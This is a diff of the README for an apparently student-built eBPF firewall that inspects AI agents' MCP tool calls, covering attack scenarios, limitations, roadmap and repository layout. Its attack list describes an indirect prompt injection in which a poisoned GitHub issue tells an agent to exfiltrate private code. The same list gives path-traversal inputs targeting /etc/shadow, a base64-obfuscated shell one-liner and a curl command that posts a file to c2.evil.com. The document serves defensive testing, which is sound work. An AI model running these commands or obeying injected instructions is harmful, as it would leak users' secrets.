-| **Groq LPU Tool Turn (`qwen/qwen3.8-27b`)** | ~320 ms | ~322 ms | Negligible |
-| **Adversarial Bypass Rate** | 100% (All attacks succeed) | **0.0% (Zero bypasses)** | **100% Threat Block** |
+1. **Indirect Prompt Injection (`demo-indirect-injection/demonstrate_attack.py`):**  
+   Simulates an agent instructed to read an untrusted public GitHub issue (`public_repo/issue_42.json`). The issue contains hidden prompt instructions ordering the agent to exfiltrate private code (`victim_workspace/private_repo/proprietary_ai_algorithm.py`). TrueIntent's Layer 1 policy blocks the file read outside permitted workspace directories.
+2. **Path Traversal Attacks:**  
+   Attempts to access system secrets via `read_file` (`/etc/shadow`, `/etc/passwd%00.png`, `/..%2f..%2f..%2fetc/shadow`). Blocked at Layer 1 via path canonicalization.
+3. **Obfuscated Shell Invocations:**  
+   Commands piped through Base64 or hex decoding routines (`echo Y2F0IC9ldGMvcGFzc3dk | base64 -d | sh`). Unwrapped by Layer 2 and blocked by Layer 3 signatures.
+4. **Outbound Data Exfiltration:**  
+   Commands attempting to leak files to remote infrastructure (`curl -X POST -d @file http://c2.evil.com`). Blocked at Layer 3 by command pattern checks.
+
+---
+
+## 8. Limitations
+
+* **Sample Size Constraints:** The evaluation used a sampled corpus of 44 attack prompts and 6 benign cases. While zero bypasses were observed among attacks reaching the firewall, this does not constitute proof that bypasses cannot exist. Similarly, the 16.7% false-positive rate is derived from a limited set of 6 benign tests.
+* **Firewall Not Tested on Refused Attacks:** 24 of 44 attacks (in the report) were refused by the LLM agent's internal safety alignment. The firewall was not directly exercised against those refused prompts in the live pipeline. A true firewall-only detection rate requires direct replay.
+* **OpenSSL Library Specificity:** TrueIntent currently instruments `libssl.so` via uprobes. Traffic from runtimes with statically linked TLS stacks (such as Go standard library `crypto/tls`, BoringSSL, or Rust `rustls`) does not traverse `libssl` symbols and is not intercepted.
+* **Unidirectional Tool Request Inspection:** Stage-I inspects outgoing tool call parameters. Tool execution results and server responses returned to the agent are not inspected for secondary prompt injections.
+* **Single Evaluation Environment:** Tests were executed on a single hardware and operating system configuration (Ubuntu 24.04 LTS, Linux kernel 6.8).
+
+---
+
+## 9. Roadmap (Stage-II)
+
+* **Direct Benchmark Replay:** Replay full benchmark sets (InjecAgent 62-tool suite, BIPIA code attacks, CyberSecEval 251 prompt injection cases) directly through the firewall pipeline without relying on agent generation.
+* **Benign Set Expansion & Policy Tuning:** Expand benign test suites across standard developer workloads and refine path configuration schemas to reduce the false-positive rate ($\le 5\%$).
+* **Additional TLS Library Instrumentation:** Add uprobe attachment targets for GnuTLS, BoringSSL, and Go `crypto/tls`.
+* **Bidirectional Response Inspection:** Intercept tool response payloads returning from MCP servers to protect agents against indirect injection embedded in retrieved data.
+* **Throughput and Concurrency Stress Testing:** Benchmark connection scaling, latency profiles, and packet handling limits under high-concurrency loads.
+* **Adaptive Adversarial Testing:** Test evasion robustness against automated search and adaptive mutation payloads designed specifically to circumvent static regex filters.
+* **Centralized Audit Logging and Administration Dashboard:** Expand persistent HMAC audit logs into an administrative management interface.
 
 ---
 
 ## 10. Repository Directory Structure
 
+The repository structure reflects the files present on disk in the `testing` branch:
+
 ```text
-try/
-├── README.md                          # Latest comprehensive project documentation
-├── RUNNING_GUIDE.md                   # Operational command reference
-├── grok_agent.py                      # Multi-turn OpenAI/Groq agent with tool calling
-├── run_all.sh                         # Unified multi-service runner
-├── run_visualizer.sh                  # One-click visualizer frontend launcher
-├── test_full_pipeline.sh              # Automated end-to-end integration test
-├── env/
-│   ├── .env                           # API keys & model engine configuration
-│   └── README.md                      # Environment variables reference
-├── frontend/
-│   ├── app.py                         # Visualizer HTTP server & SSE telemetry streaming
-│   └── index.html                     # Award-winning minimalist UI (Obsidian dark theme)
-├── demo-ips/
-│   ├── server.py                      # Local TLS MCP server (Port 8443)
-│   └── dashboard.py                   # IDS/IPS monitoring dashboard (Port 5000)
-├── demo-indirect-injection/           # Real-world prompt injection test fixtures
-│   ├── public_repo/issue_42.json      # Poisoned GitHub issue with hidden payload
-│   └── victim_workspace/private_repo/ # Proprietary algorithm target files
-├── module1-interceptor/
-│   ├── sniff_bcc_simple.py            # Linux kernel eBPF uprobe sniffer (libssl.so)
-│   └── sniff.py                       # User-space TLS stream sniffer fallback
-├── module2-parser/
-│   ├── parser.py                      # Stream reassembly & JSON-RPC 2.0 decoder
-│   └── test_parser.py                 # Parser test suite
-├── module3-policy/
-│   ├── engine.py                      # PolicyAdapter capability check
-│   └── policy.json                    # Tool capability schema & path allowlist
-├── module4-semantic/
-│   ├── inspector.py                   # Semantic ThreatDetector & Deobfuscator
-│   └── proxy/                         # Meta mcpguard reference validator
-├── module6-adversarial/
-│   ├── attack_corpus.json             # Curated red-team attack vectors
-│   └── runner.py                      # Evasion evaluation runner
-└── module7-evaluation/
-    ├── harness.py                     # Benchmark runner computing metrics
-    └── evaluation_results.csv         # Exported benchmarking latency log
+MCP-Project/
+├── demo-indirect-injection/          # Indirect prompt injection scenario
+│   ├── public_repo/                  # Simulated untrusted public issues
+│   │   └── issue_42.json             # Malicious prompt injection payload
+│   ├── victim_workspace/             # Protected simulated private repository
+│   │   └── private_repo/
+│   │       ├── .env
+│   │       └── proprietary_ai_algorithm.py
+│   └── demonstrate_attack.py         # Multi-turn injection demonstration script
+├── demo-ips/                         # Local TLS server and IPS demonstration
+│   ├── agent.py                      # Local test agent
+│   ├── agent_cloud.py                # Cloud LLM client
+│   ├── dashboard.py                  # Event audit monitoring dashboard (port 5000)
+│   ├── groq_agent.py                 # Groq cloud execution client
+│   ├── server.py                     # TLS MCP server (8443) and IPS control plane (8444)
+│   └── test_rate_limit.py            # Rate limiting test harness
+├── docs/                             # Academic report documentation
+│   ├── README.md                     # Documentation hub
+│   ├── STAGE-I-PROJECT-REPORT.md     # Complete Stage-I academic report
+│   ├── TrueIntent_Final.pdf          # Full compiled report PDF
+│   └── TrueIntent_Stage_1_Report.pdf # Stage-I report PDF
+├── frontend/                         # Interactive Flow Visualizer
+│   ├── app.py                        # Flask server for visualizer (port 8080)
+│   └── index.html                    # Visualizer UI and Kernel Lab probes
+├── module1-interceptor/              # eBPF Kernel Interception
+│   ├── build.sh                      # eBPF compilation script
+│   ├── cert.pem / key.pem            # Self-signed TLS test certificates
+│   ├── common.h                      # eBPF event structure definitions
+│   ├── setup_ebpf.sh                 # Environment setup script
+│   ├── sniff.py                      # Python socket fallback sniffer
+│   ├── sniff_bcc.py                  # BCC-based libssl uprobe interceptor
+│   ├── sniff_bcc_simple.py           # Simplified BCC interceptor used in pipeline
+│   ├── sslsniff.bpf.c                # eBPF C program hooking SSL_write / SSL_read
+│   └── vmlinux.h                     # Generated kernel BPF headers
+├── module2-parser/                   # Stream Reassembly & JSON-RPC Parsing
+│   ├── parser.py                     # Stream-aware reassembly and JSON-RPC parser
+│   └── test_parser.py                # Reassembly and framing unit tests
+├── module3-policy/                   # Capability Policy Engine (Layer 1)
+│   ├── policies/                     # Policy rulesets (defaults, overrides, scans)
+│   ├── audit_logger.py               # HMAC-chained audit logging engine
+│   ├── auth.py                       # API key hashing and authentication manager
+│   ├── engine.py                     # Pipeline policy enforcement adapter
+│   ├── policy.json                   # Tool and path capability definitions
+│   ├── policy.py                     # Core policy evaluation logic
+│   ├── secure_temp.py                # Secure temporary file management
+│   └── test_validation.py            # Policy and schema validation unit tests
+├── module4-semantic/                 # Semantic Threat Inspector (Layers 2 & 3)
+│   ├── inspector.py                  # ThreatDetector and AdvancedDeobfuscator
+│   ├── test_evasion.py               # Obfuscation and encoding evasion unit tests
+│   ├── test_parity.py                # Detection parity verification suite
+│   └── proxy/                        # Extracted Meta mcpguard reference validator
+├── module6-adversarial/              # Adversarial Red-Team Suites
+│   ├── attack_corpus.json            # Red-team test cases
+│   ├── runner.py                     # Adversarial test runner
+│   └── attack_suite/                 # Sourced attack suites and unified corpus
+│       ├── 01_agent_tool_injections/ # InjecAgent attack definitions
+│       ├── 02_indirect_prompt_injections/ # BIPIA prompt injection sets
+│       ├── 03_llm_cybersecurity_evals/ # CyberSecEval prompt injection cases
+│       ├── 04_os_command_injections/ # SecLists / PayloadsAllTheThings commands
+│       ├── 05_path_traversal_and_lfi/ # Directory traversal attack sets
+│       ├── download_benchmarks.sh    # Upstream corpus acquisition script
+│       ├── generate_unified_corpus.py# Unified corpus generation script
+│       └── unified_attack_corpus.json# Combined normalized attack vector database
+├── module7-evaluation/               # Empirical Evaluation Suites
+│   ├── benign_corpus.json            # Benign baseline payload set
+│   ├── evaluation_50_results.csv     # 50-test benchmark empirical results
+│   ├── evaluation_results.csv        # Baseline 8-test evaluation log
+│   ├── harness.py                    # Metric calculation script
+│   ├── run_50_test_agent_evaluation.py # 50-test end-to-end evaluation runner
+│   ├── run_comprehensive_opensource_benchmark.py # Expanded benchmark runner
+│   ├── run_full_ai_agent_pipeline_eval.py # Full pipeline evaluation runner
+│   ├── run_meta_microsoft_deep_eval.py # Meta/Microsoft deep evaluation runner
+│   └── run_official_repo_evaluation.py # Upstream repository evaluation runner
+├── testserver/                       # Standalone testing server
+│   ├── cert.pem / key.pem
+│   └── server.py
+├── EVALUATION.md                     # Detailed evaluation walkthrough and metrics
+├── grok_agent.py                     # CLI agent using OpenAI-compatible tool loop
+├── interactive_test.py               # Interactive CLI testing tool
+├── PRESENTATION_GUIDE.md             # Technical viva and presentation guide
+├── REPOSITORIES_EXPLANATION.md       # Upstream benchmark provenance guide
+├── run_all.sh                        # Master service launcher script
+├── run_visualizer.sh                 # Visualizer frontend launcher script
+├── test_full_pipeline.sh             # End-to-end automated pipeline test script
+└── README.md
 ```
 
 ---
 
-## 11. Defense-in-Depth Guarantee
+## 11. Configuration and LLM Agent Notes
 
-TrueIntent operates under a strict **Zero-Trust Kernel Boundary** model:
-1. **Zero Agent Modifications:** The AI agent and MCP server run unmodified in their native runtimes.
-2. **Encrypted Wire Integrity:** Encryption is maintained end-to-end; eBPF uprobes read memory directly at the boundary of `libssl.so`.
-3. **Fail-Closed Default Deny:** Any tool invocation, argument structure, or path not explicitly whitelisted in `policy.json` is rejected before execution.
-4. **Deterministic Neutralization:** Attacker payloads—whether direct, indirect, obfuscated, or chained—are terminated at the transport level with zero bytes written to disk.
+* **Configuration File (`env/.env`):**  
+  The CLI agent (`grok_agent.py`) and visualizer read API credentials from `env/.env`. Expected variables:
+  * `grokapi` or `GROK_API_KEY`: xAI Grok API key.
+  * `GROK_MODEL`: Model identifier (defaults to `grok-2-latest`).
+  * `GROK_BASE_URL`: API base URL (defaults to `https://api.x.ai/v1`).
+  * `GROQ_API_KEY`: API key for Groq Cloud LPU inference.
+* **Model Identifiers:**  
+  * `grok-2-latest`: Default model in `grok_agent.py`.
+  * `openai/gpt-oss-20b`: Used in `demo-ips/groq_agent.py` [VERIFY availability on Groq endpoint].
+  * `qwen/qwen3.8-27b` and `openai/gpt-oss-120b`: Cited in the Stage-I report as evaluation candidates [VERIFY availability on target provider].
 
 ---
 
-## 12. License
+## 12. Credits and Acknowledgements
 
-Distributed under the MIT License. See `LICENSE` for details.
+* **Development Team:** Developed by a team of three undergraduate engineers: Mohammad Moinuddin Hasan, Soham Chafale, and Pushendra Vedak at SIES Graduate School of Technology (Autonomous), affiliated with the University of Mumbai, under the guidance of Prof. Sheetal Kadam. AI-assisted development was conducted using Google Antigravity.
+* **BCC Project:** eBPF uprobe attachment patterns and interception logic are adapted from the IO Visor BCC project's `sslsniff` tool.
+* **Meta MCPGuard:** Semantic inspection argument validation structures in `module4-semantic/proxy/` are derived from Meta's open-source `mcpguard-dynamic` reference implementation.
+* **Evaluation Corpora:** Evaluation prompts incorporate test structures from Meta CyberSecEval, Microsoft BIPIA, UIUC InjecAgent, PayloadsAllTheThings, and SecLists.
